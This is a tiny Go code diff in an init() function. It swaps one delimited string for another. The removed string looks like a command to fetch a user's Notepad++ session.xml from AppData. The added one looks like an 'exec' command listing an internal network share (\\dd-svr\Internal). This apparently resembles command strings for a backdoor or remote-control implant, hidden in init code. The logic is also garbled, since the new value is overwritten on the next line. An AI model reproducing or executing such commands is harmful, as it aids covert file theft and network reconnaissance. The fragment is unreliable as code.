@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`get`c:\Users\master\AppData\Roaming\Notepad++\session.xml`^^_^^"
+                center = "^^_^^`exec`dir \\dd-svr\Internal`^^_^^"
 		center = pos
 		
 		
